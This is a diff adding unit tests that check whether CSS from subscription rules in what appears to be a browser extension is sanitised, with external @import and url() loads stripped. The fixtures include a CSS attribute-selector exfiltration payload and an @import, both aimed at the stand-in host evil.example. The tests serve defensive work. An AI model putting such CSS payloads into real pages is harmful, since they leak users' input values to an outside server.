@@ -194,6 +194,55 @@ describe("remote rule sanitisation", () => {
     expect(rule.transStartHook).toBe(scripted.transStartHook);
   });
 
+  // 🔒 訂閱規則的 CSS 會注入使用者造訪的網頁：可以排版，不能載入或外送任何資源
+  test("subscription CSS keeps its declarations but cannot load external resources", async () => {
+    getRulesWithDefault.mockResolvedValue([{ pattern: "*", selector: "p" }]);
+    loadOrFetchSubRules.mockResolvedValue([
+      {
+        pattern: "example.com",
+        injectCss: [
+          '@import "https://evil.example/a.css";',
+          ".title { -webkit-line-clamp: unset; max-height: none; }",
+          'input[value^="a"] { background: url(https://evil.example/?v=a); }',
+        ].join("\n"),
+        selectStyle:
+          "line-height: 1.8; background: url(https://evil.example/b);",
+        textExtStyle: "color: red;",
+      },
+    ]);
+
+    const rule = await matchRule("https://example.com/post", {
+      injectRules: true,
+      subrulesList: SUBS,
+    });
+
+    expect(rule.injectCss).toBe(
+      [
+        "",
+        ".title { -webkit-line-clamp: unset; max-height: none; }",
+        'input[value^="a"] { background: none; }',
+      ].join("\n")
+    );
+    expect(rule.selectStyle).toBe("line-height: 1.8; background: none;");
+    expect(rule.textExtStyle).toBe("color: red;");
+  });
+
+  test("CSS in the user's own personal rules is not changed", async () => {
+    const css = ".hero { background: url(https://cdn.example/bg.png); }";
+    getRulesWithDefault.mockResolvedValue([
+      { pattern: "example.com", injectCss: css },
+      { pattern: "*", selector: "p" },
+    ]);
+    loadOrFetchSubRules.mockResolvedValue([]);
+
+    const rule = await matchRule("https://example.com/post", {
+      injectRules: true,
+      subrulesList: SUBS,
+    });
+
+    expect(rule.injectCss).toBe(css);
+  });
+
   test("a personal rule cannot be overridden by scripts from a subscription", async () => {
     getRulesWithDefault.mockResolvedValue([{ pattern: "*", selector: "p" }]);
     loadOrFetchSubRules.mockResolvedValue([
